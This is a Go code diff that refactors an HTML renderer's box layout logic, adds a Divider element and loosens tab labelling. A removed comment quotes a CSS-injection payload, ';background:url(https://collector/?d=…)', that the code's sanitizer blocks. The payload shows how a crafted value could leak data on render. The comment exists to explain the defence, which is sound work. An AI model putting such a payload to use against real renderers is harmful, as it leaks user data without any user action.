@@ -576,6 +576,8 @@ func (r *renderer) renderKind(node wire.Node, semanticAttrs []attr) string {
 		return r.skeleton(fields)
 	case "Icon":
 		return renderIcon(fields)
+	case "Divider":
+		return r.divider(fields)
 	case "Sparkline":
 		return r.sparkline(fields)
 	case "LabelValueRow":
@@ -677,25 +679,21 @@ func printBreakClasses(fields map[string]wire.Value) string {
 
 func (r *renderer) box(_ wire.Node, fields map[string]wire.Value) string {
 	role, _ := fields["role"].(wire.Str)
+	roleTag, roleClass := boxRoleTagAndClass(string(role))
 	layout, _ := fields["layout"].(wire.Obj)
 	// Appended to whichever element this box becomes, on EVERY branch: the
 	// declaration is about THIS container, and a branch that dropped it would
 	// honour the document on some layouts and not on others.
 	brk := printBreakClasses(fields)
 
-	switch {
-	case role == "Card":
-		header := ""
-		if heading, ok := fields["heading"]; ok {
-			header = textElement("header", []attr{{"class", "fuaran-card-heading"}}, r.text(heading))
-		}
-		body := element("div", []attr{{"class", "fuaran-card-body"}}, r.childrenHTML(fields))
-		return element("section", []attr{{"class", "fuaran-layout-card" + brk}}, header+body)
-	case role == "Dashboard" || (role == "Group" && layout.Tag == "Auto"):
-		return element("div", []attr{{"class", "fuaran-layout-dashboard" + brk}}, r.childrenHTML(fields))
-	case role == "Separator":
-		return element("hr", []attr{{"class", "fuaran-layout-separator" + brk}}, "")
-	case role == "Group" && layout.Tag == "Grid":
+	var layoutClass string
+	var inlineStyle string
+	var extraAttrs []attr
+
+	switch layout.Tag {
+	case "Auto":
+		layoutClass = "fuaran-layout-dashboard"
+	case "Grid":
 		template := ""
 		if t, ok := layout.Fields["templateColumns"].(wire.Str); ok {
 			template = string(t)
@@ -706,28 +704,14 @@ func (r *renderer) box(_ wire.Node, fields map[string]wire.Value) string {
 			}
 			template = "repeat(" + strconv.FormatInt(cols, 10) + ", 1fr)"
 		}
-		// `templateColumns` is a free string on the wire that lands verbatim in a
-		// `style` attribute — the one slot in this renderer where a decoded
-		// document writes CSS. Unsanitised, a value carrying
-		// `;background:url(https://collector/?d=…)` closed the declaration, opened
-		// a second one, and fetched on RENDER with no user act, outside the egress
-		// policy that governs every href and src in the same document, while the
-		// React client dropped the identical value silently. The rule is the shared
-		// emission grammar, so every host now emits the same bytes for the same
-		// tree, and a refusal is marked on the element rather than being silent.
-		template, cssRefusalAttrs := sanitizeCSSValueForSlot("grid-template-columns", template)
+		template, extraAttrs = sanitizeCSSValueForSlot("grid-template-columns", template)
 		style := "grid-template-columns:" + template
 		if gap, ok := layout.Fields["gap"].(wire.Int); ok {
 			style += ";gap:" + strconv.FormatInt(int64(gap), 10) + "px"
 		}
-		gridAttrs := append([]attr{{"class", "fuaran-layout-grid" + brk}, {"style", style}}, cssRefusalAttrs...)
-		return element("div", gridAttrs, r.childrenHTML(fields))
-	case role == "Group" && layout.Tag == "Masonry":
-		// WIRE_FORMAT §3.6.7 — column-fill, realised with the CSS multi-column
-		// family. `grid-template-rows: masonry` is NOT the mechanism and must
-		// not be substituted: it is not deterministically supported across
-		// engines, so a document rendered through it would lay out as a masonry
-		// on some readers' browsers and as an ordinary grid on others'.
+		layoutClass = "fuaran-layout-grid"
+		inlineStyle = style
+	case "Masonry":
 		cols := int64(1)
 		if c, ok := layout.Fields["cols"].(wire.Int); ok {
 			cols = int64(c)
@@ -736,9 +720,9 @@ func (r *renderer) box(_ wire.Node, fields map[string]wire.Value) string {
 		if gap, ok := layout.Fields["gap"].(wire.Int); ok {
 			style += ";gap:" + strconv.FormatInt(int64(gap), 10) + "px"
 		}
-		return element("div", []attr{{"class", "fuaran-layout-masonry" + brk}, {"style", style}}, r.childrenHTML(fields))
+		layoutClass = "fuaran-layout-masonry"
+		inlineStyle = style
 	default:
-		// Group + Flex (the default / fallthrough).
 		dirClass := "fuaran-stack-vertical"
 		if d, ok := layout.Fields["direction"].(wire.Str); ok && d == "Horizontal" {
 			dirClass = "fuaran-stack-horizontal"
@@ -747,12 +731,29 @@ func (r *renderer) box(_ wire.Node, fields map[string]wire.Value) string {
 		if w, ok := layout.Fields["wrap"].(wire.Bool); ok && bool(w) {
 			wrap = " fuaran-stack-wrap"
 		}
-		attrs := []attr{{"class", "fuaran-layout-stack " + dirClass + wrap + brk}}
+		layoutClass = "fuaran-layout-stack " + dirClass + wrap
 		if gap, ok := layout.Fields["gap"].(wire.Int); ok {
-			attrs = append(attrs, attr{"style", "gap:" + strconv.FormatInt(int64(gap), 10) + "px"})
+			inlineStyle = "gap:" + strconv.FormatInt(int64(gap), 10) + "px"
 		}
-		return element("div", attrs, r.childrenHTML(fields))
 	}
+
+	if heading, ok := fields["heading"]; ok {
+		header := textElement("header", []attr{{"class", "fuaran-card-heading"}}, r.text(heading))
+		bodyAttrs := []attr{{"class", "fuaran-card-body " + layoutClass}}
+		if inlineStyle != "" {
+			bodyAttrs = append(bodyAttrs, attr{"style", inlineStyle})
+		}
+		bodyAttrs = append(bodyAttrs, extraAttrs...)
+		body := element("div", bodyAttrs, r.childrenHTML(fields))
+		return element(roleTag, []attr{{"class", roleClass + brk}}, header+body)
+	}
+
+	attrs := []attr{{"class", roleClass + " " + layoutClass + brk}}
+	if inlineStyle != "" {
+		attrs = append(attrs, attr{"style", inlineStyle})
+	}
+	attrs = append(attrs, extraAttrs...)
+	return element(roleTag, attrs, r.childrenHTML(fields))
 }
 
 // flexWeight renders a pane weight with six decimal places (host parity).
@@ -785,13 +786,11 @@ func (r *renderer) splitPanel(fields map[string]wire.Value) string {
 	return element("div", []attr{{"class", "fuaran-layout-split-panel"}}, leftHTML+rightHTML)
 }
 
-// tabLabel: a Box with role=Card and a heading names its tab.
+// tabLabel: a Box with a heading names its tab.
 func (r *renderer) tabLabel(child wire.Node) string {
 	if child.Kind.Tag == "Box" {
-		if role, ok := child.Kind.Fields["role"].(wire.Str); ok && role == "Card" {
-			if heading, ok := child.Kind.Fields["heading"]; ok {
-				return r.text(heading)
-			}
+		if heading, ok := child.Kind.Fields["heading"]; ok {
+			return r.text(heading)
 		}
 	}
 	return child.ID
@@ -1275,6 +1274,33 @@ func renderIcon(fields map[string]wire.Value) string {
 		attrs = append(attrs, attr{"aria-hidden", "true"})
 	}
 	return element("span", attrs, "")
+}
+
+func (r *renderer) divider(fields map[string]wire.Value) string {
+	isVertical := strValue(fields["orientation"]) == "Vertical"
+	label, hasLabel := fields["label"]
+	if !hasLabel && !isVertical {
+		return voidElement("hr", []attr{{"class", "fuaran-divider fuaran-divider-horizontal"}})
+	}
+	if !hasLabel {
+		return element("div", []attr{
+			{"class", "fuaran-divider fuaran-divider-vertical"},
+			{"role", "separator"},
+			{"aria-orientation", "vertical"},
+		}, "")
+	}
+	dirClass := ""
+	if isVertical {
+		dirClass = " fuaran-divider-vertical"
+	}
+	attrs := []attr{
+		{"class", "fuaran-divider fuaran-divider-labelled" + dirClass},
+		{"role", "separator"},
+	}
+	if isVertical {
+		attrs = append(attrs, attr{"aria-orientation", "vertical"})
+	}
+	return element("div", attrs, textElement("span", []attr{{"class", "fuaran-divider-label"}}, r.text(label)))
 }
 
 func (r *renderer) labelValueRow(fields map[string]wire.Value) string {
